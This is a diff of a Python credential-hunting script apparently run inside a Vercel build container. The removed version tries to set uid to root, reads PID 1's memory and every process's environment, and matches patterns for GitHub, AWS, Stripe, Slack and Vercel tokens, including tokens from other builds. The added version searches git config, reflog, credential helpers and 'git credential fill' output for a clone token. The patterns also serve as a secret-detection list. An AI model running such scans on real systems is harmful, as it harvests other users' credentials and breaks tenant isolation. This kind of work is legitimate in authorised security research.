@@ -1,189 +1,188 @@
-import os, re, subprocess, json
+import os, re, subprocess, json, glob
 
 print("=" * 60)
-print("HEAP SECRET SCAN — CROSS-BUILD LEAKAGE")
+print("GIT METADATA DEEP DIVE")
 print("=" * 60)
 
-import ctypes
-libc = ctypes.CDLL(None, use_errno=True)
-libc.setuid(0)
-libc.setgid(0)
-
-with open('/proc/1/maps', 'r') as f:
-    maps = f.read()
-
-# Patterns that indicate secrets from OTHER builds/users
-secret_patterns = [
-    (b'ghp_', 'GitHub PAT'),
-    (b'gho_', 'GitHub OAuth'),
-    (b'ghu_', 'GitHub User-to-server'),
-    (b'github_pat_', 'GitHub fine-grained PAT'),
-    (b'sk-', 'OpenAI/Stripe key'),
-    (b'sk_live_', 'Stripe live key'),
-    (b'sk_test_', 'Stripe test key'),
-    (b'AKIA', 'AWS Access Key'),
-    (b'npm_', 'NPM token'),
-    (b'pypi-', 'PyPI token'),
-    (b'glpat-', 'GitLab PAT'),
-    (b'xoxb-', 'Slack bot token'),
-    (b'xoxp-', 'Slack user token'),
-    (b'Bearer eyJ', 'Bearer JWT'),
-    (b'VERCEL_ARTIFACTS_TOKEN=', 'Vercel artifacts token'),
-    (b'VERCEL_OIDC_TOKEN=', 'Vercel OIDC token'),
-    (b'VERCEL_ENV_ENC_KEY=', 'Vercel env encryption key'),
-    (b'VERCEL_DEPLOYMENT_KEY=', 'Vercel deployment key'),
-    (b'-----BEGIN', 'Private key'),
-    (b'password', 'Password field'),
-    (b'secret_key', 'Secret key field'),
-    (b'api_key', 'API key field'),
-    (b'DATABASE_URL=', 'Database URL'),
-    (b'MONGODB_URI=', 'MongoDB URI'),
-    (b'REDIS_URL=', 'Redis URL'),
-    (b'POSTGRES', 'Postgres connection'),
-]
-
-# Also look for other users' GitHub tokens
-other_ghs = []
-our_ghs_ctx = None
-
-hits = {}
-total_rw_size = 0
-
-for line in maps.split('\n'):
-    if 'rw-p' not in line:
-        continue
-    parts = line.split()
-    if len(parts) < 2:
-        continue
-    addr_range = parts[0].split('-')
-    start = int(addr_range[0], 16)
-    end = int(addr_range[1], 16)
-    size = end - start
-    if size > 200 * 1024 * 1024:
-        continue
-    total_rw_size += size
-
+# 1. Full .git/config — does it contain the clone URL with token?
+print("\n--- .git/config ---")
+for path in ['.git/config', '/vercel/path0/.git/config']:
     try:
-        with open('/proc/1/mem', 'rb') as mem:
-            mem.seek(start)
-            data = mem.read(size)
-
-            for pat, desc in secret_patterns:
-                offset = 0
-                while True:
-                    idx = data.find(pat, offset)
-                    if idx == -1:
-                        break
-                    ctx_start = max(0, idx - 30)
-                    ctx_end = min(len(data), idx + 200)
-                    ctx = data[ctx_start:ctx_end]
-                    try:
-                        text = ctx.decode('utf-8', errors='replace')
-                        text = re.sub(r'[^\x20-\x7e]', ' ', text).strip()
-                        if len(text) > 10:
-                            key = f"{desc}"
-                            if key not in hits:
-                                hits[key] = []
-                            if len(hits[key]) < 5:
-                                hits[key].append(text[:300])
-                    except:
-                        pass
-                    offset = idx + len(pat)
-
-            # Count distinct ghs_ tokens (different JWT payloads = different builds)
-            offset = 0
-            while True:
-                idx = data.find(b'ghs_', offset)
-                if idx == -1:
-                    break
-                token_end = idx
-                while token_end < len(data) and token_end < idx + 600:
-                    b = data[token_end]
-                    if b < 32 or b > 126:
-                        break
-                    token_end += 1
-                candidate = data[idx:token_end].decode('ascii', errors='replace')
-                if 'jasmine' not in candidate and len(candidate) > 50:
-                    # Extract the jti from JWT to identify unique tokens
-                    try:
-                        import base64
-                        jwt_part = candidate.split('_', 2)[2].split('@')[0]
-                        payload_b64 = jwt_part.split('.')[1]
-                        payload_b64 += '=' * (4 - len(payload_b64) % 4)
-                        payload = json.loads(base64.urlsafe_b64decode(payload_b64))
-                        jti = payload.get('jti', 'unknown')
-                        ctx = payload.get('ctx', 'unknown')
-                        exp = payload.get('exp', 0)
-                        if jti not in [t[0] for t in other_ghs]:
-                            other_ghs.append((jti, ctx, exp, candidate[:80]))
-                    except:
-                        pass
-                offset = idx + 4
-
+        with open(path) as f:
+            print(f"  [{path}]:")
+            for line in f.read().split('\n'):
+                print(f"    {line}")
     except:
         pass
 
-print(f"\nTotal RW memory scanned: {total_rw_size / 1024 / 1024:.1f} MB")
+# 2. Git remote -v (verbose, shows fetch/push URLs)
+print("\n--- git remote -v ---")
+r = subprocess.run(['git', 'remote', '-v'], capture_output=True, text=True)
+print(f"  {r.stdout}")
+print(f"  stderr: {r.stderr[:200]}")
 
-print(f"\n--- Secret pattern hits ({len(hits)} types) ---")
-for desc, samples in sorted(hits.items()):
-    print(f"\n  [{desc}] ({len(samples)} hits)")
-    for s in samples:
-        print(f"    {s[:250]}")
+# 3. Git log — full history with author emails
+print("\n--- git log (all commits) ---")
+r = subprocess.run(['git', 'log', '--all', '--format=%H|%an|%ae|%cn|%ce|%s', '--max-count=50'],
+                    capture_output=True, text=True)
+for line in r.stdout.strip().split('\n'):
+    if line:
+        print(f"  {line}")
 
-print(f"\n--- Unique ghs_ tokens found: {len(other_ghs)} ---")
-for jti, ctx, exp, preview in other_ghs:
-    print(f"  jti={jti} ctx={ctx[:20]}... exp={exp} token={preview}")
+# 4. Git reflog — shows ALL operations including token-authenticated ones
+print("\n--- git reflog ---")
+r = subprocess.run(['git', 'reflog', '--all', '--max-count=50'], capture_output=True, text=True)
+for line in r.stdout.strip().split('\n'):
+    if line:
+        print(f"  {line}")
 
-# Check /proc/1/environ for ALL env vars (may contain secrets from setup)
-print("\n--- PID 1 full environ ---")
+# 5. Git stash
+print("\n--- git stash list ---")
+r = subprocess.run(['git', 'stash', 'list'], capture_output=True, text=True)
+print(f"  {r.stdout or 'empty'}")
+
+# 6. Git notes
+print("\n--- git notes ---")
+r = subprocess.run(['git', 'notes', 'list'], capture_output=True, text=True)
+print(f"  {r.stdout or 'empty'}")
+
+# 7. All branches (local + remote)
+print("\n--- git branch -a ---")
+r = subprocess.run(['git', 'branch', '-a'], capture_output=True, text=True)
+print(f"  {r.stdout}")
+
+# 8. Git tags
+print("\n--- git tag ---")
+r = subprocess.run(['git', 'tag', '-l'], capture_output=True, text=True)
+print(f"  {r.stdout or 'none'}")
+
+# 9. Packed refs
+print("\n--- .git/packed-refs ---")
 try:
-    with open('/proc/1/environ', 'rb') as f:
-        env_data = f.read()
-    entries = [e.decode('utf-8', errors='replace') for e in env_data.split(b'\x00') if e]
-    for entry in sorted(entries):
-        print(f"  {entry[:200]}")
-except Exception as e:
-    print(f"  Error: {e}")
-
-# Check all processes
-print("\n--- All processes ---")
-try:
-    for pid_dir in sorted(os.listdir('/proc')):
-        if not pid_dir.isdigit():
-            continue
-        try:
-            with open(f'/proc/{pid_dir}/cmdline', 'rb') as f:
-                cmdline = f.read().replace(b'\x00', b' ').decode('utf-8', errors='replace')
-            with open(f'/proc/{pid_dir}/status', 'r') as f:
-                status = f.read()
-            uid_line = [l for l in status.split('\n') if l.startswith('Uid:')]
-            uid = uid_line[0].split('\t')[1] if uid_line else '?'
-            print(f"  PID {pid_dir} uid={uid} cmd={cmdline[:150]}")
-        except:
-            pass
+    with open('.git/packed-refs') as f:
+        for line in f.read().split('\n')[:20]:
+            print(f"  {line}")
 except:
-    pass
+    print("  not found")
 
-# Check for other users' env in /proc/*/environ
-print("\n--- Other PIDs environ scan ---")
+# 10. FETCH_HEAD — contains the URL used for fetch (may have token)
+print("\n--- .git/FETCH_HEAD ---")
 try:
-    for pid_dir in sorted(os.listdir('/proc')):
-        if not pid_dir.isdigit() or pid_dir == '1':
-            continue
-        try:
-            with open(f'/proc/{pid_dir}/environ', 'rb') as f:
-                env = f.read()
-            entries = [e.decode('utf-8', errors='replace') for e in env.split(b'\x00') if e]
-            interesting = [e for e in entries if any(k in e.lower() for k in ['token', 'secret', 'key', 'password', 'auth', 'credential', 'api_key'])]
-            if interesting:
-                print(f"  PID {pid_dir}:")
-                for e in interesting[:10]:
-                    print(f"    {e[:200]}")
-        except:
-            pass
+    with open('.git/FETCH_HEAD') as f:
+        print(f"  {f.read()[:500]}")
 except:
-    pass
+    print("  not found")
+
+# 11. Git credential cache/store
+print("\n--- credential helpers ---")
+r = subprocess.run(['git', 'config', '--list', '--show-origin'], capture_output=True, text=True)
+for line in r.stdout.split('\n'):
+    if 'credential' in line.lower() or 'helper' in line.lower() or 'url' in line.lower():
+        print(f"  {line}")
+
+# 12. ALL files in .git/ recursively — look for token files
+print("\n--- .git/ directory tree ---")
+for root, dirs, files in os.walk('.git'):
+    depth = root.count(os.sep) - '.git'.count(os.sep)
+    if depth > 3:
+        dirs.clear()
+        continue
+    for f in files:
+        full = os.path.join(root, f)
+        size = os.path.getsize(full)
+        print(f"  {full} ({size} bytes)")
+
+# 13. Read interesting .git files for token leakage
+print("\n--- Interesting .git files content ---")
+interesting_files = [
+    '.git/config',
+    '.git/FETCH_HEAD',
+    '.git/ORIG_HEAD',
+    '.git/COMMIT_EDITMSG',
+    '.git/description',
+    '.git/info/exclude',
+]
+# Also check for credential files
+for pattern in ['.git/credentials', '.git/*token*', '.git/*secret*', '.git/*auth*']:
+    interesting_files.extend(glob.glob(pattern))
+
+for path in interesting_files:
+    try:
+        with open(path) as f:
+            content = f.read()
+            if content.strip():
+                print(f"\n  [{path}]:")
+                print(f"    {content[:300]}")
+    except:
+        pass
+
+# 14. Check if the clone is shallow or full
+print("\n--- Clone depth ---")
+if os.path.exists('.git/shallow'):
+    with open('.git/shallow') as f:
+        print(f"  SHALLOW clone: {f.read()[:200]}")
+else:
+    print("  Full clone (no .git/shallow)")
+    # Count objects
+    r = subprocess.run(['git', 'rev-list', '--all', '--count'], capture_output=True, text=True)
+    print(f"  Total commits: {r.stdout.strip()}")
+
+# 15. Git fsck — check for dangling objects (unreferenced commits/blobs)
+print("\n--- git fsck (dangling objects) ---")
+r = subprocess.run(['git', 'fsck', '--unreachable', '--no-reflogs'], capture_output=True, text=True, timeout=10)
+for line in r.stdout.split('\n')[:20]:
+    if line.strip():
+        print(f"  {line}")
+for line in r.stderr.split('\n')[:10]:
+    if line.strip():
+        print(f"  {line}")
+
+# 16. Environment variables related to git
+print("\n--- Git-related env vars ---")
+for k, v in sorted(os.environ.items()):
+    if 'git' in k.lower() or 'GIT' in k:
+        print(f"  {k}={v[:200]}")
+
+# 17. Check global git config
+print("\n--- Global git config ---")
+for path in ['/vercel/.gitconfig', '/root/.gitconfig', os.path.expanduser('~/.gitconfig')]:
+    try:
+        with open(path) as f:
+            content = f.read()
+            if content.strip():
+                print(f"  [{path}]:")
+                for line in content.split('\n'):
+                    print(f"    {line}")
+    except:
+        pass
+
+# 18. XDG git config
+print("\n--- XDG git config ---")
+for path in ['/vercel/.config/git/config', '/vercel/.config/git/credentials']:
+    try:
+        with open(path) as f:
+            print(f"  [{path}]: {f.read()[:300]}")
+    except:
+        pass
+
+# 19. Check if git-credential-store has cached the token
+print("\n--- git credential reject test ---")
+r = subprocess.run(
+    ['git', 'credential', 'fill'],
+    input='protocol=https\nhost=github.com\npath=shakedbiner/vercel-git-token-hunt.git\n\n',
+    capture_output=True, text=True, timeout=5
+)
+print(f"  stdout: {r.stdout[:500]}")
+print(f"  stderr: {r.stderr[:200]}")
+
+# 20. Check the git index for any extra tracked files
+print("\n--- git ls-files ---")
+r = subprocess.run(['git', 'ls-files', '--others', '--ignored', '--exclude-standard'],
+                    capture_output=True, text=True)
+if r.stdout.strip():
+    print(f"  Ignored/untracked: {r.stdout[:300]}")
+else:
+    print("  No extra files")
 
 print("\n" + "=" * 60)
-print("SCAN COMPLETE")
+print("GIT METADATA SCAN COMPLETE")
